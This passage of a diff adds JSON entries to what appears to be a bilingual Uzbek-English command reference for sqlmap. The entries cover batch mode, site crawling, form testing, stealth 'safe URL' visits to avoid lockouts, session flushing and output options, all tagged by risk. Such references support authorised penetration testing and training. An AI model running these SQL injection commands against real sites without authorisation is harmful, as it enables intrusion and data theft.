+      "command": "sqlmap -u \"{{URL}}\" --safe-url=\"{{URL}}\" --safe-freq=5",
+      "explanation": {
+        "uz": {
+          "summary": "Hisobni bloklanishdan saqlash uchun har N so'rovdan keyin zararsiz (xavfsiz) sahifaga tashrif buyuradi.",
+          "flags": [
+            {
+              "flag": "--safe-url",
+              "desc": "Davriy tashrif buyuriladigan xavfsiz URL."
+            },
+            {
+              "flag": "--safe-freq",
+              "desc": "Xavfsiz URL'ga tashriflar orasidagi so'rov soni."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Periodically visits a harmless page after every N requests, helping avoid account lockouts.",
+          "flags": [
+            {
+              "flag": "--safe-url",
+              "desc": "Safe URL to visit periodically."
+            },
+            {
+              "flag": "--safe-freq",
+              "desc": "Number of requests between visits to the safe URL."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "stealth"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ598N4KW0D040DCV2B2",
+      "category": "automation-misc",
+      "title": {
+        "uz": "Barcha so'rovlarga avtomatik javob berish",
+        "en": "Run fully non-interactively"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --batch",
+      "explanation": {
+        "uz": {
+          "summary": "sqlmap savol berganda har doim standart javobni tanlab, skriptlarda avtomatlashtirish uchun ishlatiladi.",
+          "flags": [
+            {
+              "flag": "--batch",
+              "desc": "Hech qachon foydalanuvchidan so'ramay, standart javobni ishlatadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Always picks the default answer to interactive prompts, making sqlmap suitable for scripting.",
+          "flags": [
+            {
+              "flag": "--batch",
+              "desc": "Never asks for input, uses the default behavior."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "beginner"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ60WQZNQQJVXWG9ZMS5",
+      "category": "automation-misc",
+      "title": {
+        "uz": "Saytni chuqurligi bo'yicha o'rganib nishonlarni topish",
+        "en": "Crawl the site for injectable links"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --crawl=3",
+      "explanation": {
+        "uz": {
+          "summary": "Berilgan URL'dan boshlab saytni belgilangan chuqurlikkacha o'rganib, topilgan har bir havolani tekshiradi.",
+          "flags": [
+            {
+              "flag": "--crawl",
+              "desc": "O'rganish chuqurligi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Crawls the site starting from the given URL up to the specified depth and tests every discovered link.",
+          "flags": [
+            {
+              "flag": "--crawl",
+              "desc": "Crawl depth."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "noisy"
+      ],
+      "risk": "noisy",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ6HFXQ01TYJ5BGCBQAB",
+      "category": "automation-misc",
+      "title": {
+        "uz": "Sahifadagi HTML formalarini test qilish",
+        "en": "Parse and test HTML forms"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --forms",
+      "explanation": {
+        "uz": {
+          "summary": "Sahifadagi HTML formalarni avtomatik aniqlab, ularning maydonlarini in'ektsiyaga tekshiradi.",
+          "flags": [
+            {
+              "flag": "--forms",
+              "desc": "Sahifadagi formalarni tahlil qilib test qiladi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Automatically detects HTML forms on the page and tests their fields for injection.",
+          "flags": [
+            {
+              "flag": "--forms",
+              "desc": "Parses and tests forms found on the target page."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "noisy"
+      ],
+      "risk": "noisy",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XJ720VS4Y4PRZ9VN8DG3",
+      "category": "automation-misc",
+      "title": {
+        "uz": "Sessiya fayllarini tozalash",
+        "en": "Flush stored session data"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --flush-session",
+      "explanation": {
+        "uz": {
+          "summary": "Berilgan nishon uchun saqlangan sessiya ma'lumotlarini o'chirib, skanerlashni toza holatdan boshlaydi.",
+          "flags": [
+            {
+              "flag": "--flush-session",
+              "desc": "Joriy nishon uchun sessiya fayllarini tozalaydi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Deletes stored session data for the given target so the scan starts from a clean state.",
+          "flags": [
+            {
+              "flag": "--flush-session",
+              "desc": "Flushes session files for the current target."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "noisy",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V5BCWN7K4CFAG8W0TDJP2A",
+      "category": "automation-misc",
+      "title": {
+        "uz": "Natijalarni maxsus papkaga saqlash",
+        "en": "Save output to a custom directory"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --output-dir={{OUTPUT}}",
+      "explanation": {
+        "uz": {
+          "summary": "Sessiya, log va dump fayllarini standart o'rniga ko'rsatilgan papkaga yozadi.",
+          "flags": [
+            {
+              "flag": "--output-dir",
+              "desc": "Natijalar yoziladigan papka."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Writes session, log and dump files into the given directory instead of the default location.",
+          "flags": [
+            {
+              "flag": "--output-dir",
+              "desc": "Directory where results are written."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url",
+        "file"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V5BCXFYEM44N7RZ9JDWEGG",
+      "category": "automation-misc",
+      "title": {
+        "uz": "Butun ishga tushirish uchun vaqt chegarasi",
+        "en": "Set an overall time limit"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --time-limit=3600",
+      "explanation": {
+        "uz": {
+          "summary": "Uzoq davom etishi mumkin bo'lgan skanerlashni belgilangan soniyadan keyin avtomatik to'xtatadi.",
+          "flags": [
+            {
+              "flag": "--time-limit",
+              "desc": "Ishga tushirish uchun vaqt chegarasi, soniyalarda."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Automatically stops a potentially long-running scan after the given number of seconds.",
+          "flags": [
+            {
+              "flag": "--time-limit",
+              "desc": "Time limit for the run, in seconds."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V5BCY8V3HM4WZAXP81M243",
+      "category": "automation-misc",
+      "title": {
+        "uz": "JSON hisobot faylini yaratish",
+        "en": "Store run results as JSON"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --report-json=report.json",
+      "explanation": {
+        "uz": {
+          "summary": "Topilgan in'ektsiya nuqtalari va natijalarni keyinroq qayta ishlash uchun JSON faylga yozadi.",
+          "flags": [
+            {
+              "flag": "--report-json",
+              "desc": "Natijalar yoziladigan JSON fayl nomi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Writes the discovered injection points and results to a JSON file for later processing.",
+          "flags": [
+            {
+              "flag": "--report-json",
+              "desc": "Name of the JSON file to write results to."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    }
+  ]
+}
